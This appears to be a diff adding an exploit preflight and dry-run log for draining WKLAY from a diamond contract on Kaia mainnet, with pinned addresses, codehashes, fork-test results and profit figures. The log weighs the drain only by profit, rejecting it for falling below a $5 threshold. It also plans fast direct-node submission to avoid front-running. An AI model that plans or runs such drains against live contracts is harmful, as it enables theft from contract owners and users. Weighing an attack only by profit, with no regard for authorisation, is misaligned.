@@ -1,0 +1,31 @@
+PREFLIGHT chain=8217 block=236398672 diamond=0x080F8b793FE69Fe9e65b5aE17b10F987c95530Bf wklay_wei=1533647943202215857 owner=0x3321D87c0b42d75B40c93B60d6cdbDCc9d5604f5
+PREFLIGHT diamond_codehash=0x9552e6cf463c18d3d58c1685a7a47ce9be9191c6014b0ad8ee518f3f463a33f8 facet_codehash=0x0f9dcc7c4b2eb4087c32548f8efeecc3b59f75a9abe7c6ae59c9544f0a79e942
+EX-367 NO-GO: gross drain is 1.533647943202215277 WKLAY = ~$0.0364 at $0.02371/KAIA;
+local net after ~2.15M gas * 27.5 gwei (~0.059 KAIA = ~$0.0014) is ~$0.0350, >140x below $5;
+ETH-treasury net after bridge/exit minimums is ~$0. No private mempool exists on Kaia; mitigation is
+minimal-latency direct-node submission and preflight balance check. Two blocks are mandatory.
+DRY-RUN (no signing, no broadcast): fork simulation at pinned Kaia block 236393763.
+Compiling 2 files with Solc 0.8.26
+Solc 0.8.26 finished in 177.35ms
+Compiler run successful with warnings:
+Warning (2072): Unused local variable.
+  --> src/KaiaDrain.sol:56:19:
+   |
+56 |         (bool ok, bytes memory ret) = DIAMOND.call(
+   |                   ^^^^^^^^^^^^^^^^
+
+
+Ran 1 test for test/Ex367Fork.t.sol:Ex367ForkTest
+[PASS] testTwoBlockExploit() (gas: 2181725)
+Logs:
+  deploy_gas: 907053
+  minted: 98040090605492181338373
+  mint_block: 236393763
+  same_block_drain_reverted: 1
+  drain_gas: 1247198
+  kaia_profit_wei: 1533647943202215277
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 1.33s (5.64ms CPU time)
+
+Ran 1 test suite in 1.33s (1.33s CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+DRY-RUN complete: no transaction signed or broadcast.
